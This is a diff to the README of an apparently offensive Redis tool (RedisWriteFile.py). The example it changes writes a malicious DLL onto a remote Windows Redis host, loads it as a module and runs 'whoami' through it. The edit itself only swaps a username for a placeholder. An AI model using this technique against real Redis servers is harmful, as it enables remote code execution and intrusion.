@@ -135,10 +135,10 @@ Windows：
 示例：
 
 ```text
-python RedisWriteFile.py --auth 123qwe --rhost=10.20.3.97 --rport=6379 --lhost=10.10.10.31 --lport=2222 --rpath="C:\Users\test\Desktop" --rfile="exp.dll" --lfile="exp.dll"
+python RedisWriteFile.py --auth 123qwe --rhost=10.20.3.97 --rport=6379 --lhost=10.10.10.31 --lport=2222 --rpath="C:\Users\<USER>\Desktop" --rfile="exp.dll" --lfile="exp.dll"
 
 redis:
-> module load C:\Users\test\Desktop\exp.dll
+> module load C:\Users\<USER>\Desktop\exp.dll
 > exp.e whoami
 ```
 
